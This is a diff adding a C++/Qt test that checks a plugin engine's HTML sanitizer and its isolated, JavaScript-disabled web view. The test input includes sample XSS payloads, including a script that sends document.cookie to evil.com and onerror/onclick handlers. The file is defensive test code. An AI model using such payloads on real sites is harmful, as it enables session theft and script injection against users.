@@ -7,10 +7,13 @@
 #include "plugins/ScriptLexer.h"
 #include "plugins/ScriptParser.h"
 #include "plugins/ScriptValue.h"
+#include "ui/PluginWebView.h"
 #include "utils/AppPaths.h"
-#include <QCoreApplication>
+#include <QApplication>
 #include <QDir>
 #include <QFile>
+#include <QWebEngineProfile>
+#include <QWebEngineSettings>
 #include <cassert>
 #include <iostream>
 #include <string>
@@ -728,8 +731,123 @@ void testHomographDetectionAndSecurityWarning() {
     std::cout << "✓ testHomographDetectionAndSecurityWarning passed." << std::endl;
 }
 
+void testPluginWebViewAndScriptSanitization() {
+    std::cout << "Running testPluginWebViewAndScriptSanitization..." << std::endl;
+
+    // 1. Test PluginWebEngineSanitizer HTML sanitization
+    QString dangerousHtml = QStringLiteral(
+        "<html><head><title>Test</title>"
+        "<script type=\"text/javascript\">alert('evil');</script>"
+        "<script>fetch('http://evil.com/cookie?c=' + document.cookie);</script>"
+        "</head>"
+        "<body>"
+        "<h2 onclick=\"alert('pwned')\">Header</h2>"
+        "<img src=\"icon.png\" onerror=\"alert('xss')\" />"
+        "<a href=\"javascript:alert('link')\">Click Here</a>"
+        "<iframe src=\"https://evil.com\"></iframe>"
+        "<object data=\"exploit.swf\"></object>"
+        "<embed src=\"test.mov\">"
+        "<p>Safe content</p>"
+        "</body></html>"
+    );
+
+    QString sanitized = PluginWebEngineSanitizer::sanitize(dangerousHtml);
+
+    // Verify all script tags stripped
+    assert(!sanitized.contains("<script", Qt::CaseInsensitive));
+    assert(!sanitized.contains("</script>", Qt::CaseInsensitive));
+    assert(!sanitized.contains("alert('evil')"));
+    assert(!sanitized.contains("document.cookie"));
+
+    // Verify event handlers stripped
+    assert(!sanitized.contains("onclick", Qt::CaseInsensitive));
+    assert(!sanitized.contains("onerror", Qt::CaseInsensitive));
+
+    // Verify javascript scheme stripped
+    assert(!sanitized.contains("javascript:", Qt::CaseInsensitive));
+
+    // Verify embedding tags stripped
+    assert(!sanitized.contains("<iframe", Qt::CaseInsensitive));
+    assert(!sanitized.contains("<object", Qt::CaseInsensitive));
+    assert(!sanitized.contains("<embed", Qt::CaseInsensitive));
+
+    // Verify safe content preserved
+    assert(sanitized.contains("Safe content"));
+    assert(sanitized.contains("Header"));
+
+    // 2. Test PluginWebView isolated memory pool and disabled JavaScript
+    PluginPermissions perms;
+    perms.allowUi = true;
+    perms.allowNetwork = false;
+
+    PluginWebView view(QStringLiteral("test.webview"), perms);
+    assert(view.profile() != nullptr);
+    assert(view.profile()->isOffTheRecord()); // Separate memory pool (PartitionAlloc), not default shared profile
+    assert(view.profile() != QWebEngineProfile::defaultProfile());
+
+    QWebEngineSettings *settings = view.pluginPage()->settings();
+    assert(!settings->testAttribute(QWebEngineSettings::JavascriptEnabled));
+    assert(!settings->testAttribute(QWebEngineSettings::LocalContentCanAccessRemoteUrls));
+    assert(!settings->testAttribute(QWebEngineSettings::LocalContentCanAccessFileUrls));
+
+    // Test setting sanitized HTML
+    view.setSanitizedHtml(dangerousHtml);
+
+    // 3. Test Declarative DSL bindings in PluginSandbox: win.add_webview, win.set_webview_html, ui.create_webview
+    PluginSandbox sandbox("test.dsl_webview", "WebView DSL Test", "1.0");
+    perms.allowUi = true;
+    sandbox.setPermissions(perms);
+
+    QString addedType;
+    QVariantMap addedProps;
+
+    UiCallbacks uiCb;
+    uiCb.createWindow = [](const QString &, const QString &, int, int) {};
+    uiCb.addWidget = [&](const QString &, const QString &type, const QVariantMap &props) {
+        addedType = type;
+        addedProps = props;
+    };
+    uiCb.showWindow = [](const QString &) {};
+    uiCb.closeWindow = [](const QString &) {};
+    uiCb.clearWindow = [](const QString &) {};
+    uiCb.showMessageBox = [](const QString &, const QString &) {};
+    sandbox.setUiCallbacks(uiCb);
+
+    ResourceLimits limits;
+    ScriptEvaluator eval(sandbox, limits);
+
+    // Call window add_webview
+    eval.executeScript(
+        "win = ui.create_window('Preview', 500, 400)\n"
+        "win.add_webview('<p>Plugin report</p><script>alert(1)</script>', 300)\n"
+    );
+    assert(addedType == "webview");
+    assert(addedProps["height"].toInt() == 300);
+    assert(!addedProps["html"].toString().contains("<script"));
+    assert(addedProps["html"].toString().contains("Plugin report"));
+
+    // Call window set_webview_html / set_html
+    eval.executeScript(
+        "win.set_webview_html('<h4>New report</h4><script>steal()</script>')\n"
+    );
+    assert(addedType == "set_html");
+    assert(!addedProps["html"].toString().contains("<script"));
+    assert(addedProps["html"].toString().contains("New report"));
+
+    // Call flat UI ui.create_webview and ui.set_webview_html
+    eval.executeScript(
+        "ui.create_webview('<div>Flat webview</div>')\n"
+        "ui.set_webview_html('<div>Updated flat webview</div>')\n"
+    );
+    assert(addedType == "set_html");
+    assert(addedProps["html"].toString().contains("Updated flat webview"));
+
+    std::cout << "✓ testPluginWebViewAndScriptSanitization passed." << std::endl;
+}
+
 int main(int argc, char *argv[]) {
-    QCoreApplication app(argc, argv);
+    qputenv("QT_QPA_PLATFORM", "offscreen");
+    QApplication app(argc, argv);
 
     std::cout << "========================================" << std::endl;
     std::cout << "Running Sandboxed Plugin Engine Tests..." << std::endl;
@@ -749,6 +867,7 @@ int main(int argc, char *argv[]) {
     testExpandedEditorAndPermissions();
     testPluginManagerErLoadingAndUninstall();
     testHomographDetectionAndSecurityWarning();
+    testPluginWebViewAndScriptSanitization();
 
     std::cout << "========================================" << std::endl;
     std::cout << "All Sandboxed Plugin Engine tests PASSED!" << std::endl;
